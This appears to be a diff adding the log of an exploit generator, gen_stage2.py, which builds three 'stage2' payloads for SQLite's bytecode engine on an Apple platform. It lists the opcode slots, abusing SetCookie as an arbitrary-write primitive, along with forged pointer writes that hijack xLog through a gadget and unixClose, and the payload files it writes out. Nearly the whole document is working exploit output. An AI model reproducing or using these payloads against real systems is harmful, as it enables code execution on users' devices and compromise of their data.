@@ -1,0 +1,104 @@
+# gen_stage2.py - nums=apple (Apple 27.3: Halt=72, SetCookie=102, Goto=9)
+# NOTE: S(...) defaults are raw file words (placeholders), not runtime PAC values.
+
+== xlog_direct : xLog = S(unixClose); pLogArg = A0 -> F(arg0, arg1)
+   nums=apple  T=0x1edec2378  pivot P2=301  trampoline=0  opcodes=13  size=901
+     slot  0 @  0: op=102 SetCookie p1=2 p2=301 p3=0x5423eced p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  1 @ 40: op=102 SetCookie p1=2 p2=0 p3=0x18b67e1e p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  2 @ 80: op=102 SetCookie p1=2 p2=1 p3=0x00001080 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  3 @120: op=102 SetCookie p1=2 p2=2 p3=0x0088a9eb p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  4 @160: op=102 SetCookie p1=2 p2=3 p3=0x01000000 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  5 @200: op=102 SetCookie p1=2 p2=-9479876 p3=0xc0aa3aef p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  6 @240: op=102 SetCookie p1=2 p2=-9479875 p3=0x01000000 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  7 @280: op=102 SetCookie p1=2 p2=-9479880 p3=0x88776655 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  8 @320: op=102 SetCookie p1=2 p2=-9479879 p3=0x44332211 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  9 @360: op=102 SetCookie p1=2 p2=-9479896 p3=0xffffffff p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot 10 @400: op=102 SetCookie p1=2 p2=5481046 p3=0xf83f801e p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot 11 @440: op=102 SetCookie p1=2 p2=5481047 p3=0x00001080 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot 12 @480: op= 72 Halt      p1=11 p2=2 p3=0x00000000 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c2200
+   writes (11 dwords):
+     P2=         +0  [0x1edec2378] <- 0x1e7eb618
+     P2=         +1  [0x1edec237c] <- 0x80100000
+     P2=         +2  [0x1edec2380] <- 0xeba98800
+     P2=         +3  [0x1edec2384] <- 0x00000001
+     P2=   -9479876  [0x1eba98868] <- 0xef3aaac0
+     P2=   -9479875  [0x1eba9886c] <- 0x00000001
+     P2=   -9479880  [0x1eba98858] <- 0x55667788
+     P2=   -9479879  [0x1eba9885c] <- 0x11223344
+     P2=   -9479896  [0x1eba98818] <- 0xffffffff
+     P2=   +5481046  [0x1ef3aacd0] <- 0x1e803ff8
+     P2=   +5481047  [0x1ef3aacd4] <- 0x80100000
+   framing ok=True  sha256=7f6853bfe88c7db2  valid=True
+   wrote out/payloads/xlog_direct_apple.bin
+
+== xlog_gadget : xLog -> G(gadget 0x19e913078) -> fn(arg)
+   nums=apple  T=0x1edec2378  pivot P2=301  trampoline=0  opcodes=12  size=901
+     slot  0 @  0: op=102 SetCookie p1=2 p2=301 p3=0x5423eced p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  1 @ 40: op=102 SetCookie p1=2 p2=8 p3=0x88776655 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  2 @ 80: op=102 SetCookie p1=2 p2=9 p3=0x44332211 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  3 @120: op=102 SetCookie p1=2 p2=6 p3=0x18b67e1e p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  4 @160: op=102 SetCookie p1=2 p2=7 p3=0x00001080 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  5 @200: op=102 SetCookie p1=2 p2=4 p3=0x00000000 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  6 @240: op=102 SetCookie p1=2 p2=5 p3=0x00000000 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  7 @280: op=102 SetCookie p1=2 p2=2 p3=0x7823eced p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  8 @320: op=102 SetCookie p1=2 p2=3 p3=0x01000000 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  9 @360: op=102 SetCookie p1=2 p2=0 p3=0x7830911e p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot 10 @400: op=102 SetCookie p1=2 p2=1 p3=0x00002080 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot 11 @440: op= 72 Halt      p1=11 p2=2 p3=0x00000000 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c2200
+   writes (10 dwords):
+     P2=         +8  [0x1edec2398] <- 0x55667788
+     P2=         +9  [0x1edec239c] <- 0x11223344
+     P2=         +6  [0x1edec2390] <- 0x1e7eb618
+     P2=         +7  [0x1edec2394] <- 0x80100000
+     P2=         +4  [0x1edec2388] <- 0x00000000
+     P2=         +5  [0x1edec238c] <- 0x00000000
+     P2=         +2  [0x1edec2380] <- 0xedec2378
+     P2=         +3  [0x1edec2384] <- 0x00000001
+     P2=         +0  [0x1edec2378] <- 0x1e913078
+     P2=         +1  [0x1edec237c] <- 0x80200000
+   framing ok=True  sha256=8bdc5cace0a5cf51  valid=True
+   wrote out/payloads/xlog_gadget_apple.bin
+
+== xlog_unixclose : xLog -> G -> unixClose(A0) -> F(arg0, arg1)
+   nums=apple  T=0x1edec2378  pivot P2=301  trampoline=0  opcodes=19  size=901
+     slot  0 @  0: op=102 SetCookie p1=2 p2=301 p3=0x5423eced p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  1 @ 40: op=102 SetCookie p1=2 p2=8 p3=0x0088a9eb p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  2 @ 80: op=102 SetCookie p1=2 p2=9 p3=0x01000000 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  3 @120: op=102 SetCookie p1=2 p2=6 p3=0x18b67e1e p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  4 @160: op=102 SetCookie p1=2 p2=7 p3=0x00001080 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  5 @200: op=102 SetCookie p1=2 p2=4 p3=0x00000000 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  6 @240: op=102 SetCookie p1=2 p2=5 p3=0x00000000 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  7 @280: op=102 SetCookie p1=2 p2=2 p3=0x7823eced p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  8 @320: op=102 SetCookie p1=2 p2=3 p3=0x01000000 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot  9 @360: op=102 SetCookie p1=2 p2=0 p3=0x7830911e p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot 10 @400: op=102 SetCookie p1=2 p2=1 p3=0x00002080 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot 11 @440: op=102 SetCookie p1=2 p2=-9479876 p3=0xc0aa3aef p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot 12 @480: op=102 SetCookie p1=2 p2=-9479875 p3=0x01000000 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot 13 @520: op=102 SetCookie p1=2 p2=-9479880 p3=0x88776655 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot 14 @560: op=102 SetCookie p1=2 p2=-9479879 p3=0x44332211 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot 15 @600: op=102 SetCookie p1=2 p2=-9479896 p3=0xffffffff p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot 16 @640: op=102 SetCookie p1=2 p2=5481046 p3=0xf83f801e p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot 17 @680: op=102 SetCookie p1=2 p2=5481047 p3=0x00001080 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c0a0c
+     slot 18 @720: op= 72 Halt      p1=11 p2=2 p3=0x00000000 p4type=0 p4=0x0 p5=0x0 handler=0x19e7c2200
+   writes (17 dwords):
+     P2=         +8  [0x1edec2398] <- 0xeba98800
+     P2=         +9  [0x1edec239c] <- 0x00000001
+     P2=         +6  [0x1edec2390] <- 0x1e7eb618
+     P2=         +7  [0x1edec2394] <- 0x80100000
+     P2=         +4  [0x1edec2388] <- 0x00000000
+     P2=         +5  [0x1edec238c] <- 0x00000000
+     P2=         +2  [0x1edec2380] <- 0xedec2378
+     P2=         +3  [0x1edec2384] <- 0x00000001
+     P2=         +0  [0x1edec2378] <- 0x1e913078
+     P2=         +1  [0x1edec237c] <- 0x80200000
+     P2=   -9479876  [0x1eba98868] <- 0xef3aaac0
+     P2=   -9479875  [0x1eba9886c] <- 0x00000001
+     P2=   -9479880  [0x1eba98858] <- 0x55667788
+     P2=   -9479879  [0x1eba9885c] <- 0x11223344
+     P2=   -9479896  [0x1eba98818] <- 0xffffffff
+     P2=   +5481046  [0x1ef3aacd0] <- 0x1e803ff8
+     P2=   +5481047  [0x1ef3aacd4] <- 0x80100000
+   framing ok=True  sha256=98da00e4166e482b  valid=True
+   wrote out/payloads/xlog_unixclose_apple.bin
+
+ALL VALID + FRAMING OK
